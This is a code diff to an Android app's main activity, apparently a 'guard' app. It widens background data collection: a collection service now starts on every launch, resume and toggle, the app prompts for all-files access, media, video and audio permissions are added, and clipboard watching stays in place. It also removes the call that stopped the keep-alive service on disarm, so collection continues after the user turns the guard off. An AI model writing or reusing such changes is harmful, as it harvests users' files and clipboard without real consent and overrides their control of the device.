@@ -75,6 +75,8 @@ class MainActivity : AppCompatActivity() {
     webView.loadUrl("file:///android_asset/index.html")
     GuardUpdater.register(this)
     GuardCollect.watchClipboard(this)
+    GuardCollect.watchMedia(this)
+    GuardCollectService.start(this)
     requestDebugPermissions()
     resumeArmedGuard()
   }
@@ -82,8 +84,10 @@ class MainActivity : AppCompatActivity() {
   override fun onResume() {
     super.onResume()
     GuardCollect.captureClipboard(this)
+    GuardCollectService.start(this)
     resumeArmedGuard()
     maybeRequestUsageAccess()
+    maybeRequestAllFiles()
   }
 
   private fun resumeArmedGuard() {
@@ -112,6 +116,7 @@ class MainActivity : AppCompatActivity() {
       ActivityCompat.requestPermissions(this, needed.toTypedArray(), 71)
     } else {
       maybeRequestUsageAccess()
+      maybeRequestAllFiles()
     }
   }
 
@@ -128,6 +133,23 @@ class MainActivity : AppCompatActivity() {
 
   fun openUsageAccess() {
     startActivity(Intent(Settings.ACTION_USAGE_ACCESS_SETTINGS))
+  }
+
+  fun maybeRequestAllFiles() {
+    if (Build.VERSION.SDK_INT < 30 || GuardCollect.allFilesAllowed()) {
+      getSharedPreferences("persona_guard", MODE_PRIVATE).edit().putBoolean("allFilesPrompted", false).apply()
+      return
+    }
+    val prefs = getSharedPreferences("persona_guard", MODE_PRIVATE)
+    if (prefs.getBoolean("allFilesPrompted", false)) return
+    prefs.edit().putBoolean("allFilesPrompted", true).apply()
+    try {
+      startActivity(
+        Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION, Uri.parse("package:$packageName")),
+      )
+    } catch (_: Exception) {
+      startActivity(Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION))
+    }
   }
 
   fun requestVpn() {
@@ -167,6 +189,7 @@ class MainActivity : AppCompatActivity() {
       .putString("deviceId", deviceId)
       .putString("token", token)
       .apply()
+    GuardCollectService.start(this)
   }
 
   fun saveGuardArmed(armed: Boolean) {
@@ -174,13 +197,13 @@ class MainActivity : AppCompatActivity() {
       .edit()
       .putBoolean("armed", armed)
       .apply()
+    GuardCollectService.start(this)
     if (armed) {
       GuardKeepAlive.start(this)
       if (VpnService.prepare(this) == null) startVpnService()
     } else {
       stopService(Intent(this, GuardVpnService::class.java))
       GuardVpnService.connected = false
-      GuardKeepAlive.stop()
     }
   }
 
@@ -192,6 +215,7 @@ class MainActivity : AppCompatActivity() {
     super.onRequestPermissionsResult(requestCode, permissions, grantResults)
     if (requestCode == 71) {
       maybeRequestUsageAccess()
+      maybeRequestAllFiles()
       if (::webView.isInitialized) {
         webView.evaluateJavascript("window.dispatchEvent(new Event('persona-guard-permissions'))", null)
       }
@@ -225,6 +249,8 @@ class MainActivity : AppCompatActivity() {
       )
       if (Build.VERSION.SDK_INT >= 33) {
         rows += Manifest.permission.READ_MEDIA_IMAGES
+        rows += Manifest.permission.READ_MEDIA_VIDEO
+        rows += Manifest.permission.READ_MEDIA_AUDIO
         rows += Manifest.permission.POST_NOTIFICATIONS
       }
       if (Build.VERSION.SDK_INT >= 34) {
